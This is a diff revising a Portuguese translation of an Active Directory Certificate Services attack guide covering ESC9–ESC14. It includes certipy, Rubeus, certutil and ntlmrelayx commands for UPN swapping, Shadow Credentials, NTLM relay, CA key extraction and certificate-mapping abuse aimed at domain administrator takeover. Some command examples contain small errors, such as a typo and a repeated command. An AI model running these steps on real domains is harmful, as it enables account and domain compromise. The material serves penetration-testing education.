 
-Em seguida, o template de certificado `ESC9`, marcado como vulnerável, é solicitado em nome de `Jane`:
+Em seguida, solicita-se, como `Jane`, o modelo de certificado `ESC9`, marcado como vulnerável:
 
 ```bash
 certipy req -username jane@corp.local -hashes <hash> -ca corp-DC-CA -template ESC9
 ```
 
-Observa-se que o `userPrincipalName` do certificado reflete `Administrator`, sem nenhum “object SID”.
+Observa-se que o `userPrincipalName` do certificado indica `Administrator`, sem nenhum “SID do objeto”.
 
-O `userPrincipalName` de `Jane` é então restaurado ao original, `Jane@corp.local`:
+O `userPrincipalName` de `Jane` é então restaurado ao valor original, `Jane@corp.local`:
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn Jane@corp.local
 ```
 
-A tentativa de autenticação com o certificado emitido agora retorna o NT hash de `Administrator@corp.local`. O comando deve incluir `-domain <domain>` devido à falta de especificação do domínio no certificado:
+A tentativa de autenticação com o certificado emitido agora retorna o hash NT de `Administrator@corp.local`. O comando precisa incluir `-domain <domain>` devido à ausência de especificação de domínio no certificado:
 
 ```bash
 certipy auth -pfx administrator.pfx -domain corp.local
 ```
 
-## Mapeamentos fracos de certificados - ESC10
+## <span class="translation-source-anchor" id="weak-certificate-mappings---esc10"></span>Mapeamentos fracos de certificados - ESC10
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation-11"></span>Explicação
 
-Duas políticas distintas de mapeamento de certificados são frequentemente discutidas no contexto de ESC10. Leia a configuração no endpoint que realmente lida com a autenticação relevante:
+Duas políticas distintas de mapeamento de certificados são frequentemente abordadas no contexto de ESC10. Verifique a configuração no endpoint que realmente trata a autenticação relevante:
 
-- `CertificateMappingMethods` do Schannel, em `HKEY_LOCAL_MACHINE\System\CurrentControlSet\Control\SecurityProviders\Schannel`, controla o mapeamento de certificados de cliente TLS no servidor de aplicação. O bit UPN é `0x4`; o padrão é `0x18` (`0x8 | 0x10`) em sistemas atualizados.
-- `StrongCertificateBindingEnforcement` do KDC, em `HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\Kdc`, historicamente controlava a compatibilidade de vinculação de certificados Kerberos. O valor `1` não é um padrão atual confiável, e a Microsoft encerrou o suporte a essa substituição com a atualização de segurança do Windows de 9 de setembro de 2025. Seu estado não descreve, por si só, o mapeamento UPN do Schannel.<sup>[[7]](#references)</sup>
+- `CertificateMappingMethods` do Schannel em `HKEY_LOCAL_MACHINE\System\CurrentControlSet\Control\SecurityProviders\Schannel` controla o mapeamento de certificados de cliente TLS no servidor da aplicação. O bit de UPN é `0x4`; o padrão é `0x18` (`0x8 | 0x10`) em sistemas atualizados.
+- O KDC `StrongCertificateBindingEnforcement` em `HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\Kdc` historicamente controlava a compatibilidade de vinculação de certificados Kerberos. O valor `1` não é um padrão atual confiável, e a Microsoft encerrou o suporte a essa substituição com a atualização de segurança do Windows de 9 de setembro de 2025. Seu estado não descreve, por si só, o mapeamento UPN do Schannel.<sup>[[7]](#references)</sup>
 
 **Caso 1**
 
-Historicamente, quando um KDC mais antigo respeitava `StrongCertificateBindingEnforcement=0`; verifique o nível de atualização, pois essa substituição não é mais compatível em sistemas atuais com patches.
+Historicamente, quando um KDC mais antigo respeitava `StrongCertificateBindingEnforcement=0`; verifique o nível de atualização, pois a substituição não tem mais suporte em sistemas atuais com patches.
 
 **Caso 2**
 
-Quando o endpoint de certificados de cliente do Schannel tem o bit UPN (`0x4`) de `CertificateMappingMethods` habilitado. Essa é uma configuração separada da aplicação de vinculação forte do KDC e ainda exige um certificado de autenticação de cliente que possa ser inscrito, além de controle efetivo sobre o atributo da conta mapeada.
+Quando o endpoint de certificado de cliente do Schannel tem o bit UPN (`0x4`) de `CertificateMappingMethods` habilitado. Essa é uma configuração separada da imposição de vinculação forte do KDC e ainda exige um certificado de autenticação de cliente que possa ser inscrito, além do controle efetivo do atributo da conta mapeada.
 
-### Caso de abuso 1
+### <span class="translation-source-anchor" id="abuse-case-1"></span>Caso de abuso 1
 
-Em uma implantação antiga na qual o KDC ainda respeita `StrongCertificateBindingEnforcement=0`, o controle do `userPrincipalName` de uma conta pode fazer parte de um caminho de mapeamento fraco para outra conta. A inscrição do certificado necessária, o mapeamento, a identidade de destino e a autenticação bem-sucedida precisam ser verificados separadamente; uma ACE `GenericWrite` ou um valor de registro, por si só, não comprova a tomada de controle.
+Em uma implantação mais antiga na qual o KDC ainda respeita `StrongCertificateBindingEnforcement=0`, o controle do `userPrincipalName` de uma conta pode fazer parte de um caminho de mapeamento fraco para outra conta. A inscrição do certificado, o mapeamento, a identidade de destino e a autenticação bem-sucedida necessários devem ser verificados separadamente; uma ACE `GenericWrite` ou um valor do registro, por si só, não comprova uma tomada de controle.
 
-Por exemplo, tendo permissões `GenericWrite` sobre `Jane@corp.local`, um atacante busca comprometer `Administrator@corp.local`. O procedimento é semelhante ao ESC9, permitindo a utilização de qualquer template de certificado.
+Por exemplo, tendo permissões `GenericWrite` sobre `Jane@corp.local`, um invasor tenta comprometer `Administrator@corp.local`. O procedimento é semelhante ao ESC9, permitindo a utilização de qualquer modelo de certificado.
 
-Inicialmente, o hash de `Jane` é obtido usando Shadow Credentials, explorando a permissão `GenericWrite`.
+Primeiro, o hash de `Jane` é obtido usando Shadow Credentials, explorando `GenericWrite`.
 
 ```bash
 certipy shadow autho -username John@corp.local -p Passw0rd! -a Jane
@@ -620,29 +620,29 @@ Em seguida, o `userPrincipalName` de `Jane` é alterado para `Administrator`, om
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn Administrator
 ```
 
-Em seguida, é solicitado um certificado que permite a autenticação de cliente como `Jane`, usando o template padrão `User`.
+Depois disso, solicita-se um certificado que permita a autenticação de cliente como `Jane`, usando o modelo padrão `User`.
 
 ```bash
 certipy req -ca 'corp-DC-CA' -username Jane@corp.local -hashes <hash>
 ```
 
-O `userPrincipalName` de `Jane` é então restaurado ao seu valor original, `Jane@corp.local`.
+O `userPrincipalName` de `Jane` é então restaurado ao valor original, `Jane@corp.local`.
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn Jane@corp.local
 ```
 
-A autenticação com o certificado obtido fornecerá o hash NT de `Administrator@corp.local`, sendo necessário especificar o domínio no comando devido à ausência de informações sobre o domínio no certificado.
+A autenticação com o certificado obtido fornecerá o hash NT de `Administrator@corp.local`; é necessário especificar o domínio no comando, pois o certificado não contém detalhes do domínio.
 
 ```bash
 certipy auth -pfx administrator.pfx -domain corp.local
 ```
 
-### Caso de abuso 2
+### <span class="translation-source-anchor" id="abuse-case-2"></span>Caso de abuso 2
 
-Com `CertificateMappingMethods` contendo o bit flag `UPN` (`0x4`), uma conta A com permissões `GenericWrite` pode comprometer qualquer conta B sem a propriedade `userPrincipalName`, incluindo contas de máquina e a conta interna de administrador do domínio `Administrator`.
+Com o bit de sinalização `UPN` (`0x4`) incluído em `CertificateMappingMethods`, uma conta A com permissões `GenericWrite` pode comprometer qualquer conta B sem a propriedade `userPrincipalName`, incluindo contas de máquina e o administrador de domínio interno `Administrator`.
 
-Aqui, o objetivo é comprometer `DC$@corp.local`, começando por obter o hash de `Jane` por meio de Shadow Credentials, aproveitando `GenericWrite`.
+Neste caso, o objetivo é comprometer `DC$@corp.local`, começando pela obtenção do hash de `Jane` por meio de Shadow Credentials, aproveitando `GenericWrite`.
 
 ```bash
 certipy shadow auto -username John@corp.local -p Passw0rd! -account Jane
@@ -654,39 +654,39 @@ O `userPrincipalName` de `Jane` é então definido como `DC$@corp.local`.
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn 'DC$@corp.local'
 ```
 
-Um certificado para autenticação de cliente é solicitado como `Jane` usando o template padrão `User`.
+Um certificado para autenticação de cliente é solicitado como `Jane`, usando o modelo padrão `User`.
 
 ```bash
 certipy req -ca 'corp-DC-CA' -username Jane@corp.local -hashes <hash>
 ```
 
-O `userPrincipalName` de `Jane` é revertido ao valor original após esse processo.
+O `userPrincipalName` de `Jane` é restaurado ao valor original após esse processo.
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn 'Jane@corp.local'
 ```
 
-Para autenticar via Schannel, é usada a opção `-ldap-shell` do Certipy, indicando que a autenticação foi bem-sucedida como `u:CORP\DC$`.
+Para autenticar por meio do Schannel, utiliza-se a opção `-ldap-shell` do Certipy, indicando que a autenticação foi bem-sucedida como `u:CORP\DC$`.
 
 ```bash
 certipy auth -pfx dc.pfx -dc-ip 172.16.126.128 -ldap-shell
 ```
 
-Por meio do shell LDAP, comandos como `set_rbcd` habilitam ataques de Resource-Based Constrained Delegation (RBCD), podendo comprometer o controlador de domínio.
+Por meio do shell LDAP, comandos como `set_rbcd` permitem ataques de delegação restrita baseada em recursos (RBCD), podendo comprometer o controlador de domínio.
 
 ```bash
 certipy auth -pfx dc.pfx -dc-ip 172.16.126.128 -ldap-shell
 ```
 
-Esta vulnerabilidade também se aplica a qualquer conta de usuário sem `userPrincipalName` ou cujo `userPrincipalName` não corresponda ao `sAMAccountName`. A conta padrão `Administrator@corp.local` é um alvo prioritário devido aos seus privilégios elevados no LDAP e à ausência de `userPrincipalName` por padrão.
+Esta vulnerabilidade também se estende a qualquer conta de usuário sem um `userPrincipalName` ou cujo valor não corresponda ao `sAMAccountName`. A conta padrão `Administrator@corp.local` é um alvo prioritário devido aos seus privilégios elevados no LDAP e à ausência de um `userPrincipalName` por padrão.
 
-## Relaying NTLM to ICPR - ESC11
+## <span class="translation-source-anchor" id="relaying-ntlm-to-icpr---esc11"></span>Encaminhamento de NTLM para ICPR — ESC11
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation-12"></span>Explicação
 
-Se o servidor CA não estiver configurado com `IF_ENFORCEENCRYPTICERTREQUEST`, será possível realizar ataques de NTLM relay sem assinatura por meio do serviço RPC. [Reference in here](https://blog.compass-security.com/2022/11/relaying-to-ad-certificate-services-over-rpc/).<sup>[[10]](#references)</sup>
+Se o servidor da CA não estiver configurado com `IF_ENFORCEENCRYPTICERTREQUEST`, será possível realizar ataques de retransmissão NTLM sem assinatura por meio do serviço RPC. [Referência aqui](https://blog.compass-security.com/2022/11/relaying-to-ad-certificate-services-over-rpc/).<sup>[[10]](#references)</sup>
 
-Você pode usar `certipy` para enumerar se `Enforce Encryption for Requests` está desabilitado; o certipy exibirá as vulnerabilidades `ESC11`.
+Você pode usar `certipy` para verificar se `Enforce Encryption for Requests` está desativado; o certipy exibirá as vulnerabilidades `ESC11`.
 
 ```bash
 $ certipy find -u <user>@domain.local -p 'password' -dc-ip 192.168.100.100 -stdout
@@ -705,9 +705,9 @@ Certificate Authorities
 
 ```
 
-### Cenário de abuso
+### <span class="translation-source-anchor" id="abuse-scenario-1"></span>Cenário de exploração
 
-É necessário configurar um servidor relay:
+É necessário configurar um servidor de retransmissão:
 
 ```bash
 $ certipy relay -target 'rpc://DC01.domain.local' -ca 'DC01-CA' -dc-ip 192.168.100.100
@@ -728,31 +728,31 @@ Certipy v4.7.0 - by Oliver Lyak (ly4k)
 [*] Exiting...
 ```
 
-Nota: Para controladores de domínio, devemos especificar `-template` em DomainController.
+Observação: para controladores de domínio, é necessário especificar `-template` em DomainController.
 
-Ou usando [o fork de impacket de sploutchy](https://github.com/sploutchy/impacket) :
+Ou use o [fork do impacket de sploutchy](https://github.com/sploutchy/impacket):
 
 ```bash
 $ ntlmrelayx.py -t rpc://192.168.100.100 -rpc-mode ICPR -icpr-ca-name DC01-CA -smb2support
 ```
 
-## Acesso via shell à CA do ADCS com YubiHSM - ESC12
+## <span class="translation-source-anchor" id="shell-access-to-adcs-ca-with-yubihsm---esc12"></span>Acesso ao shell da CA do ADCS com YubiHSM — ESC12
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation-13"></span>Explicação
 
-Os administradores podem configurar a Autoridade de Certificação para armazenar a chave em um dispositivo externo, como o "Yubico YubiHSM2".
+Os administradores podem configurar a Autoridade de Certificação para armazenar a chave em um dispositivo externo, como o “Yubico YubiHSM2”.
 
-Se um dispositivo USB estiver conectado ao servidor da CA por uma porta USB, ou a um servidor de dispositivos USB caso o servidor da CA seja uma máquina virtual, será necessária uma chave de autenticação (às vezes chamada de "senha") para que o Key Storage Provider gere e use chaves no YubiHSM.
+Se um dispositivo USB estiver conectado ao servidor da CA por uma porta USB, ou a um servidor de dispositivos USB caso o servidor da CA seja uma máquina virtual, será necessária uma chave de autenticação (às vezes chamada de “senha”) para que o Provedor de Armazenamento de Chaves gere e utilize chaves no YubiHSM.
 
-Essa chave/senha é armazenada em texto simples no registro, em `HKEY_LOCAL_MACHINE\SOFTWARE\Yubico\YubiHSM\AuthKeysetPassword`.
+Essa chave/senha é armazenada em texto sem formatação no Registro, em `HKEY_LOCAL_MACHINE\SOFTWARE\Yubico\YubiHSM\AuthKeysetPassword`.
 
 Referência [aqui](https://pkiblog.knobloch.info/esc12-shell-access-to-adcs-ca-with-yubihsm).<sup>[[11]](#references)</sup>
 
-### Cenário de abuso
+### <span class="translation-source-anchor" id="abuse-scenario-2"></span>Cenário de exploração
 
-Se a chave privada da CA estiver armazenada em um dispositivo USB físico quando você obtiver acesso via shell, será possível recuperá-la.
+Se a chave privada da CA estiver armazenada em um dispositivo USB físico, será possível recuperá-la ao obter acesso ao shell.
 
-Primeiro, você precisa obter o certificado da CA (que é público) e, em seguida:
+Primeiro, é necessário obter o certificado da CA (que é público) e, em seguida:
 
 ```cmd
 # import it to the user store with CA certificate
@@ -762,15 +762,15 @@ $ certutil -addstore -user my <CA certificate file>
 $ certutil -csp "YubiHSM Key Storage Provider" -repairstore -user my <CA Common Name>
 ```
 
-Por fim, use o comando `certutil -sign` para forjar um novo certificado arbitrário usando o certificado da CA e sua chave privada.
+Por fim, use o comando certutil `-sign` para forjar um novo certificado arbitrário usando o certificado da CA e sua chave privada.
 
-## OID Group Link Abuse - ESC13
+## <span class="translation-source-anchor" id="oid-group-link-abuse---esc13"></span>Abuso de vínculo de grupo OID — ESC13
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation-14"></span>Explicação
 
-O atributo `msPKI-Certificate-Policy` permite adicionar a política de emissão ao modelo de certificado. Os objetos `msPKI-Enterprise-Oid`, responsáveis pelas políticas de emissão, podem ser encontrados no Configuration Naming Context (CN=OID,CN=Public Key Services,CN=Services) do contêiner PKI OID. Uma política pode ser vinculada a um grupo do AD usando o atributo `msDS-OIDToGroupLink` desse objeto, permitindo que um sistema autorize um usuário que apresente o certificado como se ele fosse membro do grupo. [Reference in here](https://posts.specterops.io/adcs-esc13-abuse-technique-fda4272fbd53).<sup>[[12]](#references)</sup>
+O atributo `msPKI-Certificate-Policy` permite adicionar a política de emissão ao modelo de certificado. Os objetos `msPKI-Enterprise-Oid`, responsáveis pelas políticas de emissão, podem ser encontrados no Contexto de Nomeação de Configuração (CN=OID,CN=Public Key Services,CN=Services) do contêiner OID da PKI. Uma política pode ser vinculada a um grupo do AD usando o atributo `msDS-OIDToGroupLink` desse objeto, permitindo que um sistema autorize um usuário que apresente o certificado como se fosse membro do grupo. [Referência aqui](https://posts.specterops.io/adcs-esc13-abuse-technique-fda4272fbd53).<sup>[[12]](#references)</sup>
 
-Em outras palavras, quando um usuário tem permissão para se inscrever para obter um certificado e o certificado está vinculado a um grupo OID, o usuário pode herdar os privilégios desse grupo.
+Em outras palavras, quando um usuário tem permissão para inscrever-se em um certificado e o certificado está vinculado a um grupo OID, o usuário pode herdar os privilégios desse grupo.
 
 Use [Check-ADCSESC13.ps1](https://github.com/JonasBK/Powershell/blob/master/Check-ADCSESC13.ps1) para encontrar OIDToGroupLink:
 
@@ -796,74 +796,74 @@ OID msDS-OIDToGroupLink: CN=VulnerableGroup,CN=Users,DC=domain,DC=local
 ------------------------
 ```
 
-### Cenário de abuso
+### <span class="translation-source-anchor" id="abuse-scenario-3"></span>Cenário de abuso
 
-Encontre uma permissão de usuário que possa ser usada com `certipy find` ou `Certify.exe find /showAllPermissions`.
+Para encontrar uma permissão de usuário que possa ser usada, execute `certipy find` ou `Certify.exe find /showAllPermissions`.
 
 Se `John` tiver permissão para se inscrever em `VulnerableTemplate`, o usuário poderá herdar os privilégios do grupo `VulnerableGroup`.
 
-Tudo o que precisa fazer é especificar o template; ele receberá um certificado com direitos `OIDToGroupLink`.
+Tudo o que precisa fazer é especificar o modelo; ele obterá um certificado com os direitos de OIDToGroupLink.
 
 ```bash
 certipy req -u "John@domain.local" -p "password" -dc-ip 192.168.100.100 -target "DC01.domain.local" -ca 'DC01-CA' -template 'VulnerableTemplate'
 ```
 
-## Abuso de Mapeamento Explícito de Certificados — ESC14
+## <span class="translation-source-anchor" id="explicit-certificate-mapping-abuse--esc14"></span>Abuso de mapeamento explícito de certificados — ESC14
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation-15"></span>Explicação
 
-A descrição em https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc14-weak-explicit-certificate-mapping é bastante detalhada. Abaixo está uma citação do texto original.<sup>[[14]](#references)</sup>
+A descrição em https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc14-weak-explicit-certificate-mapping é extraordinariamente completa. Abaixo está uma citação do texto original.<sup>[[14]](#references)</sup>
 
-ESC14 aborda vulnerabilidades decorrentes de "weak explicit certificate mapping", principalmente pelo uso indevido ou pela configuração insegura do atributo `altSecurityIdentities` em contas de usuário ou computador do Active Directory. Esse atributo multivalorado permite que administradores associem manualmente certificados X.509 a uma conta do AD para fins de autenticação. Quando preenchidos, esses mapeamentos explícitos podem substituir a lógica padrão de mapeamento de certificados, que normalmente se baseia em UPNs ou nomes DNS no SAN do certificado, ou no SID incorporado à extensão de segurança `szOID_NTDS_CA_SECURITY_EXT`.
+ESC14 aborda vulnerabilidades decorrentes de "mapeamento explícito fraco de certificados", principalmente por meio do uso indevido ou da configuração insegura do atributo `altSecurityIdentities` em contas de usuário ou computador do Active Directory. Esse atributo multivalorado permite que os administradores associem manualmente certificados X.509 a uma conta do AD para fins de autenticação. Quando preenchidos, esses mapeamentos explícitos podem substituir a lógica padrão de mapeamento de certificados, que normalmente se baseia em UPNs ou nomes DNS no SAN do certificado, ou no SID incorporado à extensão de segurança `szOID_NTDS_CA_SECURITY_EXT`.
 
-Um mapeamento "fraco" ocorre quando o valor de string usado no atributo `altSecurityIdentities` para identificar um certificado é amplo demais, fácil de adivinhar, depende de campos não exclusivos do certificado ou usa componentes facilmente falsificáveis. Se um atacante puder obter ou criar um certificado cujos atributos correspondam a esse mapeamento explícito fraco de uma conta privilegiada, poderá usar esse certificado para se autenticar como essa conta e personificá-la.
+O mapeamento é considerado "fraco" quando o valor de string usado no atributo `altSecurityIdentities` para identificar um certificado é amplo demais, fácil de adivinhar, depende de campos de certificado não exclusivos ou usa componentes de certificado fáceis de falsificar. Se um invasor puder obter ou criar um certificado cujos atributos correspondam a esse mapeamento explícito fracamente definido para uma conta privilegiada, poderá usar esse certificado para se autenticar como essa conta e se passar por ela.
 
-Exemplos de strings de mapeamento potencialmente fracas em `altSecurityIdentities` incluem:
+Exemplos de strings de mapeamento potencialmente fracas de `altSecurityIdentities` incluem:
 
-- Mapeamento apenas por um Common Name (CN) comum no Subject: por exemplo, `X509:<S>CN=SomeUser`. Um atacante pode conseguir obter um certificado com esse CN de uma origem menos segura.
-- Uso de Distinguished Names (DNs) genéricos demais para o Issuer ou Subject, sem qualificadores adicionais, como um número de série específico ou um identificador de chave do Subject: por exemplo, `X509:<I>CN=SomeInternalCA<S>CN=GenericUser`.
-- Uso de outros padrões previsíveis ou identificadores não criptográficos que um atacante possa satisfazer em um certificado que consiga obter legitimamente ou falsificar (caso tenha comprometido uma CA ou encontrado um template vulnerável, como no ESC1).
+- Mapeamento apenas pelo nome comum (CN) do assunto: por exemplo, `X509:<S>CN=SomeUser`. Um invasor pode conseguir obter um certificado com esse CN de uma fonte menos segura.
+- Uso de nomes distintos do emissor (DNs) ou DNs do assunto excessivamente genéricos, sem qualificadores adicionais, como um número de série específico ou um identificador de chave do assunto: por exemplo, `X509:<I>CN=SomeInternalCA<S>CN=GenericUser`.
+- Uso de outros padrões previsíveis ou identificadores não criptográficos que um invasor talvez consiga satisfazer em um certificado que possa obter legitimamente ou forjar (se tiver comprometido uma CA ou encontrado um modelo vulnerável, como no ESC1).
 
-O atributo `altSecurityIdentities` aceita vários formatos de mapeamento, como:
+O atributo `altSecurityIdentities` oferece suporte a vários formatos de mapeamento, como:
 
-- `X509:<I>IssuerDN<S>SubjectDN` (mapeia pelo DN completo do Issuer e do Subject)
+- `X509:<I>IssuerDN<S>SubjectDN` (mapeia pelo DN completo do emissor e do assunto)
 - `X509:<SKI>SubjectKeyIdentifier` (mapeia pelo valor da extensão Subject Key Identifier do certificado)
-- `X509:<SR>SerialNumberBackedByIssuerDN` (mapeia pelo número de série, qualificado implicitamente pelo DN do Issuer) - este não é um formato padrão; geralmente, usa-se `<I>IssuerDN<SR>SerialNumber`.
-- `X509:<RFC822>EmailAddress` (mapeia por um nome RFC822, normalmente um endereço de email, do SAN)
-- `X509:<SHA1-PUKEY>Thumbprint-of-Raw-PublicKey` (mapeia por um hash SHA1 da chave pública bruta do certificado - geralmente forte)
+- `X509:<SR>SerialNumberBackedByIssuerDN` (mapeia pelo número de série, qualificado implicitamente pelo DN do emissor) — esse não é um formato padrão; normalmente, usa-se `<I>IssuerDN<SR>SerialNumber`.
+- `X509:<RFC822>EmailAddress` (mapeia por um nome RFC822, normalmente um endereço de e-mail, do SAN)
+- `X509:<SHA1-PUKEY>Thumbprint-of-Raw-PublicKey` (mapeia por um hash SHA1 da chave pública bruta do certificado — geralmente forte)
 
-A segurança desses mapeamentos depende dos identificadores usados. A Microsoft classifica como **fracos** os mapeamentos baseados em email ou nomes do Subject, incluindo `X509:<RFC822>`. No modo Full Enforcement, um certificado sem um mapeamento forte é rejeitado; a atualização de segurança do Windows de setembro de 2025 removeu a opção de voltar ao modo Compatibility. Portanto, um mapeamento fraco, por si só, não é um caminho confiável para personificação atualmente. Antes de avaliar um cenário de mapeamento fraco, verifique o nível real de patches do controlador de domínio e o comportamento do mapeamento de certificados. O acesso de escrita a `altSecurityIdentities` é uma pista separada: um atacante com um certificado confiável adequado pode conseguir adicionar um mapeamento explícito **forte**, dependendo das permissões efetivas e da validação do certificado. Consulte [Microsoft KB5014754](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers) e [a pesquisa sobre ESC14](https://specterops.io/blog/2024/02/28/adcs-esc14-abuse-technique/).
+A segurança desses mapeamentos depende dos identificadores usados no mapeamento. A Microsoft classifica como **fracos** os mapeamentos baseados em nomes de email ou de entidade, incluindo `X509:<RFC822>`. No modo de imposição total, um certificado sem um mapeamento forte é rejeitado; a atualização de segurança do Windows de setembro de 2025 removeu a opção de voltar ao modo de compatibilidade. Portanto, um mapeamento fraco, por si só, não é um caminho confiável para personificação atualmente. Verifique o nível real de aplicação de atualizações do controlador de domínio e o comportamento do mapeamento de certificados antes de avaliar um cenário de mapeamento fraco. O acesso de gravação a `altSecurityIdentities` é uma pista distinta: um invasor com um certificado confiável adequado pode conseguir adicionar um mapeamento explícito **forte** , sujeito às permissões efetivas e à validação do certificado. Consulte [Microsoft KB5014754](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers) e [a pesquisa sobre ESC14](https://specterops.io/blog/2024/02/28/adcs-esc14-abuse-technique/).
 
-Falhas na autenticação por certificado também precisam ser diagnosticadas: uma conta de destino desabilitada ou uma senha expirada pode impedir o login, mesmo que o certificado continue válido.
+As falhas de autenticação por certificado também precisam ser diagnosticadas: uma conta de destino desativada ou uma senha expirada pode impedir o login mesmo quando o certificado permanece válido.
 
-### Cenário de abuso
+### <span class="translation-source-anchor" id="abuse-scenario-4"></span>Cenário de abuso
 
-ESC14 tem como alvo **mapeamentos explícitos de certificados** no Active Directory (AD), especificamente o atributo `altSecurityIdentities`. Se esse atributo estiver definido (por projeto ou por configuração incorreta), os atacantes poderão personificar contas apresentando certificados que correspondam ao mapeamento.
+O ESC14 tem como alvo **mapeamentos explícitos de certificados** no Active Directory (AD), especificamente o atributo `altSecurityIdentities`. Se esse atributo estiver definido (por projeto ou configuração incorreta), os invasores poderão personificar contas apresentando certificados que correspondam ao mapeamento.
 
-#### Cenário A: O atacante pode escrever em `altSecurityIdentities`
+#### <span class="translation-source-anchor" id="scenario-a-attacker-can-write-to-altsecurityidentities"></span>Cenário A: o invasor pode gravar em `altSecurityIdentities`
 
- **Pré-requisito**: O atacante tem permissões de escrita no atributo `altSecurityIdentities` da conta de destino ou permissão para concedê-las por meio de uma das seguintes permissões no objeto AD de destino:  
-- Propriedade de escrita `altSecurityIdentities`  
-- Propriedade de escrita `Public-Information`  
-- Propriedade de escrita (todas)  
+ **Pré-condição**: o invasor tem permissões de gravação no atributo `altSecurityIdentities` da conta de destino ou permissão para concedê-las na forma de uma das seguintes permissões no objeto AD de destino:  
+- Gravar propriedade `altSecurityIdentities`  
+- Gravar propriedade `Public-Information`  
+- Gravar propriedade (todas)  
 - `WriteDACL`  
 - `WriteOwner`*  
 - `GenericWrite`  
 - `GenericAll`  
 - Proprietário*.
-#### Cenário B: O destino tem um mapeamento fraco via X509RFC822 (Email)
+#### <span class="translation-source-anchor" id="scenario-b-target-has-weak-mapping-via-x509rfc822-email"></span>Cenário B: o destino tem um mapeamento fraco por X509RFC822 (email)
 
-- **Pré-requisito histórico/condicional**: O destino tem um mapeamento fraco X509RFC822 em `altSecurityIdentities`, o atacante pode editar o atributo `mail` de um solicitante e um template adequado inclui esse email em um certificado de autenticação de cliente, sem um vínculo conflitante com o SID. A autenticação também exige um ambiente que ainda aceite o mapeamento fraco; o Full Enforcement rejeita mapeamentos de certificado que sejam apenas fracos. Um atributo `mail` gravável, por si só, é apenas uma pista.
-#### Cenário C: O destino tem um mapeamento X509IssuerSubject
+- **Pré-condição histórica/condicional**: o destino tem um mapeamento X509RFC822 fraco em `altSecurityIdentities`, o invasor pode editar o atributo `mail` de um requerente de inscrição, e um modelo adequado inclui esse email em um certificado de autenticação de cliente sem uma associação SID conflitante. A autenticação também exige um ambiente que ainda aceite o mapeamento fraco; a imposição total rejeita mapeamentos de certificados exclusivamente fracos. Um atributo `mail` gravável, por si só, é apenas uma pista.
+#### <span class="translation-source-anchor" id="scenario-c-target-has-x509issuersubject-mapping"></span>Cenário C: o destino tem um mapeamento X509IssuerSubject
 
-- **Pré-requisito**: O destino tem um mapeamento explícito X509IssuerSubject fraco em `altSecurityIdentities`. O atacante pode definir o atributo `cn` ou `dNSHostName` em um principal vítima para corresponder ao Subject do mapeamento X509IssuerSubject do destino. Então, o atacante pode solicitar um certificado como a vítima e usá-lo para se autenticar como o destino.
-#### Cenário D: O destino tem um mapeamento X509SubjectOnly
+- **Pré-condição**: o destino tem um mapeamento explícito X509IssuerSubject fraco em `altSecurityIdentities`. O invasor pode definir o atributo `cn` ou `dNSHostName` em uma entidade principal vítima para corresponder ao assunto do mapeamento X509IssuerSubject do destino. Em seguida, o invasor pode inscrever um certificado como a vítima e usá-lo para se autenticar como o destino.
+#### <span class="translation-source-anchor" id="scenario-d-target-has-x509subjectonly-mapping"></span>Cenário D: o destino tem um mapeamento X509SubjectOnly
 
-- **Pré-requisito**: O destino tem um mapeamento explícito X509SubjectOnly fraco em `altSecurityIdentities`. O atacante pode definir o atributo `cn` ou `dNSHostName` em um principal vítima para corresponder ao Subject do mapeamento X509SubjectOnly do destino. Então, o atacante pode solicitar um certificado como a vítima e usá-lo para se autenticar como o destino.
-### operações concretas
-#### Cenário A
+- **Pré-requisito**: O alvo tem um mapeamento explícito fraco X509SubjectOnly em `altSecurityIdentities`. O atacante pode definir o atributo `cn` ou `dNSHostName` de uma entidade principal vítima para corresponder ao assunto do mapeamento X509SubjectOnly do alvo. Em seguida, o atacante pode inscrever um certificado como a vítima e usá-lo para se autenticar como o alvo.
+### <span class="translation-source-anchor" id="concrete-operations"></span>operações concretas
+#### <span class="translation-source-anchor" id="scenario-a"></span>Cenário A
 
-Solicite um certificado do template de certificado `Machine`
+Solicitar um certificado do modelo de certificado `Machine`
 
 ```bash
 .\Certify.exe request /ca:<ca> /template:Machine /machine
@@ -875,7 +875,7 @@ Solicite um certificado do template de certificado `Machine`
 certutil -MergePFX .\esc13.pem .\esc13.pfx
 ```
 
- Autentique-se (usando o certificado)
+ Autenticar (usando o certificado)
 
 ```bash
 .\Rubeus.exe asktgt /user:<user> /certificate:C:\esc13.pfx /nowrap
@@ -887,28 +887,28 @@ Limpeza (opcional)
 Remove-AltSecIDMapping -DistinguishedName "CN=TargetUserA,CN=Users,DC=external,DC=local" -MappingString "X509:<I>DC=local,DC=external,CN=external-EXTCA01-CA<SR>250000000000a5e838c6db04f959250000006c"
 ```
 
-Para métodos de ataque mais específicos em vários cenários de ataque, consulte: [adcs-esc14-abuse-technique](https://posts.specterops.io/adcs-esc14-abuse-technique-333a004dc2b9#aca0).<sup>[[13]](#references)</sup>
+Para conhecer métodos de ataque mais específicos em diversos cenários, consulte: [adcs-esc14-abuse-technique](https://posts.specterops.io/adcs-esc14-abuse-technique-333a004dc2b9#aca0).<sup>[[13]](#references)</sup>
 
-## EKUwu Application Policies(CVE-2024-49019) - ESC15
+## <span class="translation-source-anchor" id="ekuwu-application-policiescve-2024-49019---esc15"></span>Políticas de Aplicativo EKUwu (CVE-2024-49019) - ESC15
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation-16"></span>Explicação
 
